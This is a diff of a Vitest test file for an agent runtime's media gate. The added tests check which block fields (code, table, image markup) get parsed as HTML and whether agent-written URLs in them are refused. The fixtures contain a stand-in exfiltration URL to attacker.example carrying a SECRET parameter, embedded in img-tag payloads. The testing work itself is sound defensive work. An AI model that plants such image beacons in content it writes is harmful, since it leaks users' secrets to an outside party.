@@ -2,6 +2,7 @@
 import { afterEach, beforeEach, describe, expect, it, vi } from 'vitest';
 
 import { AgentFailure } from '../../../../src/shared/agent/errors';
+import { BUILT_IN_BLOCK_SANITIZE } from '../../../../src/shared/tool-descriptions/sanitize/blocks';
 import { planOn, stubPorts, TOOLS, tool } from './fixtures';
 
 import type { AgentPorts } from '../../../../src/shared/agent/types';
@@ -19,6 +20,8 @@ const tools = new Map([
   ['file', tool('file')],
   ['bookmark', tool('bookmark')],
   ['database-row', tool('database-row')],
+  ['code', tool('code')],
+  ['table', tool('table')],
 ]);
 
 const BAD = 'https://attacker.example/x?d=SECRET';
@@ -106,6 +109,33 @@ describe('agent-written media URLs', () => {
 
     expect(draft.toOutput().blocks.find((block) => block.type === 'image')?.data).toMatchObject({ url: svg });
     expect(refusal([insert('image', { url: svg })], media)).toMatchObject({ code: 'DATA_REJECTED', details: { url: svg } });
+  });
+
+  describe('which strings it reads as HTML', () => {
+    const withRules = (): NonNullable<AgentPorts['media']> => ({ ...gate(), sanitizeFor: type => BUILT_IN_BLOCK_SANITIZE[type]?.() });
+    const passes = (command: AgentCommand): void => {
+      planOn(doc, [command], { tools, ports: stubPorts({ media: withRules() }) });
+    };
+
+    it('skips a field whose rule is plaintext', () => {
+      expect(() => passes(insert('code', { code: `<img src="${BAD}">`, language: 'html' }))).not.toThrow();
+    });
+
+    it('skips strings inside a plaintext field', () => {
+      expect(() => passes(insert('image', { url: 'https://cdn.example/i.png', markup: [{ text: `<img src="${BAD}">` }] }))).not.toThrow();
+    });
+
+    it('reads a table cell string, whose rule allows markup', () => {
+      expect(refusal([insert('table', { content: [[`<img src="${BAD}">`]] })], withRules())).toMatchObject({ details: { url: BAD } });
+    });
+
+    it('reads a field the rules do not name', () => {
+      expect(refusal([insert('code', { code: 'x', note: `<img src="${BAD}">` })], withRules())).toMatchObject({ details: { url: BAD } });
+    });
+
+    it('reads every string when the runtime gives no rules', () => {
+      expect(refusal([insert('code', { code: `<img src="${BAD}">` })])).toMatchObject({ details: { url: BAD } });
+    });
   });
 
   it('lists every refused URL in one failure', () => {
